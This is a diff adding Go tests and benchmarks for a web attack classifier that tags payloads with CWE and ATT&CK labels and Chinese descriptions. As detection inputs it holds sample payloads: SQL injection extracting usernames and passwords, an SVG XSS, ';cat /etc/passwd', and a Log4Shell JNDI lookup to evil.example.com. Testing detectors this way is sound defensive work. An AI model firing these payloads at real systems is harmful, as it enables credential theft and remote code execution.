@@ -1045,3 +1045,260 @@ func TestHardenedEvasionsSmugglingHTTPQuotasAndBoundedDoS(t *testing.T) {
 	}
 }
 
+func TestTaxonomyChineseCWEAndOnDemandATTACK(t *testing.T) {
+	allClasses := append([]string{}, secvec.AllAttackPayloadClasses()...)
+	allClasses = append(allClasses, secvec.AllBenignPayloadClasses()...)
+	allClasses = append(allClasses,
+		secvec.ReqAuthLogin, secvec.ReqAdminControl, secvec.ReqDataQuery, secvec.ReqBulkExport,
+		secvec.ReqFileUpload, secvec.ReqDebugMetadata, secvec.ReqWebhookRPC, secvec.ReqStaticAsset,
+		secvec.RespNormalAPI, secvec.RespNormalPage, secvec.RespAuthDenied, secvec.RespBizError,
+		secvec.RespStackTraceLeak, secvec.RespSecretConfigLeak, secvec.RespDirListing, secvec.RespCmdEcho, secvec.RespAbnormalDump,
+		secvec.TfcNormalUser, secvec.TfcNormalAPIClient, secvec.TfcReconScan, secvec.TfcCredentialBrute,
+		secvec.TfcExploitBlocked, secvec.TfcExploitSucceeded, secvec.TfcSensitiveLeak, secvec.TfcAIAgentProbe,
+		secvec.WireNormal, secvec.WireFragmentBypass, secvec.WireC2Beacon, secvec.WireDNSTunnel,
+		secvec.WireSlowDoS, secvec.WireRawProtoExploit, secvec.WireReconSweep, secvec.WireHighFreqFuzzer, secvec.WireAIAgentSession,
+	)
+	if len(allClasses) != 59 {
+		t.Fatalf("expected all 59 builtin classes, got %d", len(allClasses))
+	}
+	for _, cls := range allClasses {
+		m := secvec.LookupClassMeta(cls)
+		if m.CNName == "" || m.CNDescription == "" {
+			t.Errorf("class %s missing Chinese metadata: CNName=%q CNDescription=%q", cls, m.CNName, m.CNDescription)
+		}
+		if m.IsAttack {
+			if m.CWE == "" || m.AttackID == "" || m.AttackTactic == "" {
+				t.Errorf("attack class %s missing CWE/ATT&CK fields: CWE=%q AttackID=%q Tactic=%q", cls, m.CWE, m.AttackID, m.AttackTactic)
+			}
+			cweName, cweMit := secvec.LookupCWECN(m.CWE)
+			if cweName == "" || cweMit == "" {
+				t.Errorf("CWE %s for %s missing Chinese knowledge", m.CWE, cls)
+			}
+			tech := secvec.LookupATTACKTechnique(m.AttackID)
+			if tech.CNName == "" || tech.KillChainCN == "" || tech.DefaultMitigationCN == "" {
+				t.Errorf("ATT&CK technique %s for %s missing Chinese knowledge", m.AttackID, cls)
+			}
+			tac := secvec.LookupATTACKTactic(m.AttackTactic)
+			if tac.CNName == "" || tac.Name == "" {
+				t.Errorf("ATT&CK tactic %s for %s missing Chinese knowledge", m.AttackTactic, cls)
+			}
+		}
+	}
+
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+
+	// 1. Rich attack verdicts include CWE, ATT&CK ID, Chinese name/description, credibility, tier, and explanation,
+	// while keeping deep ATT&CK card lazy (nil) until EnrichATTACK() is explicitly invoked.
+	attackCases := []struct {
+		payload string
+		wantCWE string
+		wantATT string
+	}{
+		{"1' UNION ALL SELECT username,password FROM admin_users-- ", "CWE-89", "T1190"},
+		{"<svg onload=alert(document.domain)>", "CWE-79", "T1059.007"},
+		{";cat /etc/passwd", "CWE-78", "T1059"},
+		{"${jndi:ldap://evil.example.com/Exploit}", "CWE-917", "T1190"},
+	}
+	for _, tc := range attackCases {
+		v := secvec.EmbedPayload2xString(tc.payload)
+		pred := pm.Predict2x(v)
+		if !pred.IsAttack {
+			t.Fatalf("expected attack for %q, got %s", tc.payload, pred.Label)
+		}
+		if pred.CWE != tc.wantCWE || pred.AttackID != tc.wantATT {
+			t.Errorf("payload %q expected CWE=%s ATT=%s, got CWE=%s ATT=%s", tc.payload, tc.wantCWE, tc.wantATT, pred.CWE, pred.AttackID)
+		}
+		if pred.CNName == "" || pred.CNDescription == "" || pred.ExplanationCN == "" || pred.Tier == "" || pred.Credibility <= 0 {
+			t.Errorf("payload %q missing direct Chinese fields: %+v", tc.payload, pred)
+		}
+		if pred.ATTACK != nil {
+			t.Errorf("payload %q expected lazy ATTACK nil before EnrichATTACK()", tc.payload)
+		}
+		brief := pred.BriefCN()
+		if !strings.Contains(brief, tc.wantCWE) || !strings.Contains(brief, pred.CNName) || !strings.Contains(brief, "% 概率") {
+			t.Errorf("BriefCN %q unexpected format for %s", brief, tc.wantCWE)
+		}
+		att := pred.EnrichATTACK()
+		if att == nil || att.TechniqueCN == "" || att.TacticCN == "" || att.CWENameCN == "" || att.MitigationCN == "" || att.KillChainPhaseCN == "" {
+			t.Errorf("EnrichATTACK incomplete for %q: %+v", tc.payload, att)
+		}
+		rawJSON, err := json.Marshal(pred)
+		if err != nil {
+			t.Fatalf("json.Marshal(pred): %v", err)
+		}
+		js := string(rawJSON)
+		for _, wantKey := range []string{`"cwe"`, `"attack_id"`, `"cn_name"`, `"cn_description"`, `"explanation_cn"`, `"credibility"`, `"tier"`, `"attack_report"`} {
+			if !strings.Contains(js, wantKey) {
+				t.Errorf("JSON output missing %s: %s", wantKey, js)
+			}
+		}
+
+		// Zero-alloc Fast Path must agree on CWE, Label, CNName, Confidence, Credibility, Tier
+		fast := pm.PredictFast2x(v)
+		if fast.Label != pred.Label || fast.CWE != pred.CWE || fast.AttackID != pred.AttackID ||
+			fast.CNName != pred.CNName || fast.CNDescription != pred.CNDescription ||
+			fast.Tier != pred.Tier || math.Abs(float64(fast.Confidence-pred.Confidence)) > 1e-6 ||
+			math.Abs(float64(fast.Credibility-pred.Credibility)) > 1e-6 {
+			t.Errorf("PredictFast2x mismatch with Predict2x: fast=%+v pred=%+v", fast, pred)
+		}
+		if fast.TopK != nil || fast.TopDrivers != nil || fast.ExplanationCN != "" || fast.ATTACK != nil {
+			t.Errorf("PredictFast2x unexpectedly populated slow-path fields")
+		}
+	}
+
+	// 2. Benign verdicts clear CWE/ATT&CK and yield TierBenign + Chinese descriptions
+	benignDDL := "CREATE TABLE orders (id BIGINT PRIMARY KEY, user_id BIGINT NOT NULL);"
+	bVec := secvec.EmbedPayload2xString(benignDDL)
+	bPred := pm.Predict2x(bVec)
+	if bPred.IsAttack || bPred.CWE != "" || bPred.AttackID != "" || bPred.Credibility != 0 || bPred.Tier != secvec.TierBenign {
+		t.Errorf("unexpected benign fields: %+v", bPred)
+	}
+	if bPred.CNName == "" || bPred.CNDescription == "" || bPred.ExplanationCN == "" {
+		t.Errorf("benign prediction missing Chinese descriptions: %+v", bPred)
+	}
+
+	// 3. Zero-allocation guarantee for PredictFast2x & Cascade RunVec2xFast
+	sqliVec := secvec.EmbedPayload2xString("1' UNION ALL SELECT username,password FROM admin_users-- ")
+	allocsPredict := testing.AllocsPerRun(200, func() {
+		p := pm.PredictFast2x(sqliVec)
+		if p.CWE == "" {
+			t.Fatal("empty CWE")
+		}
+	})
+	if allocsPredict != 0 {
+		t.Fatalf("expected PredictFast2x to allocate 0 objects/op, got %.2f allocs/op", allocsPredict)
+	}
+	allocsChain := testing.AllocsPerRun(200, func() {
+		p := eng.PayloadChain.RunVec2xFast(sqliVec)
+		if p.CWE == "" {
+			t.Fatal("empty CWE")
+		}
+	})
+	if allocsChain != 0 {
+		t.Fatalf("expected Chain.RunVec2xFast to allocate 0 objects/op, got %.2f allocs/op", allocsChain)
+	}
+
+	// 4. HTTP full flow AttackerProfile & ParamHits carry Chinese fields + CWE
+	req := []byte("GET /api/items?id=1'%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\r\nHost: shop.example.com\r\nUser-Agent: Mozilla/5.0\r\n\r\n")
+	resp := []byte("HTTP/1.1 500 Internal Server Error\r\nContent-Type: text/plain\r\n\r\nYou have an error in your SQL syntax near 'UNION SELECT'")
+	rep := eng.AnalyzeHTTP(req, resp, secvec.FlowMeta{LatencyMs: 22})
+	if !rep.Attacker.IsAttacker || rep.Attacker.RoleCN == "" || rep.Attacker.CWE == "" || rep.Attacker.SummaryCN == "" {
+		t.Errorf("expected AttackerProfile with Chinese/CWE enrichment, got %+v", rep.Attacker)
+	}
+	if len(rep.ParamHits) == 0 || rep.ParamHits[0].Verdict.CWE != "CWE-89" || rep.ParamHits[0].Verdict.ExplanationCN == "" {
+		t.Errorf("expected HTTP ParamHits[0] with CWE-89 & ExplanationCN, got %+v", rep.ParamHits)
+	}
+}
+
+func BenchmarkPredict2xFastZeroAlloc(b *testing.B) {
+	pm, _ := secvec.DefaultPayloadModel()
+	samples := [4]secvec.PVec2x{
+		secvec.EmbedPayload2xString("550e8400-e29b-41d4-a716-446655440000"),
+		secvec.EmbedPayload2xString("10086"),
+		secvec.EmbedPayload2xString(`{"page":1,"size":20,"sort":"created_at","filter":"active_orders"}`),
+		secvec.EmbedPayload2xString("10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- "),
+	}
+	b.ReportAllocs()
+	b.ResetTimer()
+	for i := 0; i < b.N; i++ {
+		_ = pm.PredictFast2x(samples[i&3])
+	}
+}
+
+func BenchmarkPredict2xRichExplain(b *testing.B) {
+	pm, _ := secvec.DefaultPayloadModel()
+	samples := [4]secvec.PVec2x{
+		secvec.EmbedPayload2xString("550e8400-e29b-41d4-a716-446655440000"),
+		secvec.EmbedPayload2xString("10086"),
+		secvec.EmbedPayload2xString(`{"page":1,"size":20,"sort":"created_at","filter":"active_orders"}`),
+		secvec.EmbedPayload2xString("10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- "),
+	}
+	b.ReportAllocs()
+	b.ResetTimer()
+	for i := 0; i < b.N; i++ {
+		_ = pm.Predict2x(samples[i&3])
+	}
+}
+
+func BenchmarkPredict2xWithOnDemandATTACK(b *testing.B) {
+	pm, _ := secvec.DefaultPayloadModel()
+	var ring [20]secvec.PVec2x // Realistic 95% benign + 5% attack WAF traffic mix
+	ben := []string{
+		"10086",
+		"550e8400-e29b-41d4-a716-446655440000",
+		`{"page":1,"size":20,"sort":"created_at","filter":"active_orders"}`,
+		"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+		"/api/v2/catalog/products/electronics?sort=popular",
+	}
+	for i := 0; i < 19; i++ {
+		ring[i] = secvec.EmbedPayload2xString(ben[i%len(ben)])
+	}
+	ring[19] = secvec.EmbedPayload2xString("10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- ")
+	b.ReportAllocs()
+	b.ResetTimer()
+	for i := 0; i < b.N; i++ {
+		p := pm.PredictFast2x(ring[i%20])
+		if p.IsAttack {
+			_ = p.EnrichATTACK()
+		}
+	}
+}
+
+func BenchmarkShort512EmbedAndPredictFast(b *testing.B) {
+	pm, _ := secvec.DefaultPayloadModel()
+	samples := [][]byte{
+		[]byte("550e8400-e29b-41d4-a716-446655440000"),
+		[]byte("10086"),
+		[]byte(`{"page":1,"size":20,"sort":"created_at","filter":"active_orders"}`),
+		[]byte("10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- "),
+	}
+	b.SetBytes(int64(len(samples[3])))
+	b.ReportAllocs()
+	b.ResetTimer()
+	for i := 0; i < b.N; i++ {
+		v := secvec.EmbedPayload2x(samples[i&3])
+		_ = pm.PredictFast2x(v)
+	}
+}
+
+func BenchmarkShort512EmbedAndPredictParallel(b *testing.B) {
+	pm, _ := secvec.DefaultPayloadModel()
+	samples := [][]byte{
+		[]byte("550e8400-e29b-41d4-a716-446655440000"),
+		[]byte("10086"),
+		[]byte(`{"page":1,"size":20,"sort":"created_at","filter":"active_orders"}`),
+		[]byte("10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- "),
+	}
+	b.ReportAllocs()
+	b.ResetTimer()
+	b.RunParallel(func(pb *testing.PB) {
+		i := 0
+		for pb.Next() {
+			v := secvec.EmbedPayload2x(samples[i&3])
+			_ = pm.PredictFast2x(v)
+			i++
+		}
+	})
+}
+
+func BenchmarkAnalyzeHTTPFullFlow(b *testing.B) {
+	eng, _ := secvec.NewDefaultEngine()
+	req := []byte("POST /api/v1/orders/search?page=1&size=20 HTTP/1.1\r\nHost: api.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nContent-Type: application/json\r\n\r\n{\"status\":\"paid\",\"keyword\":\"laptop\"}")
+	resp := []byte("HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{\"code\":0,\"data\":{\"total\":2,\"items\":[{\"id\":101,\"title\":\"Pro 16\"}]}}")
+	meta := secvec.FlowMeta{LatencyMs: 15}
+	b.SetBytes(int64(len(req) + len(resp)))
+	b.ReportAllocs()
+	b.ResetTimer()
+	for i := 0; i < b.N; i++ {
+		_ = eng.AnalyzeHTTP(req, resp, meta)
+	}
+}
+
+
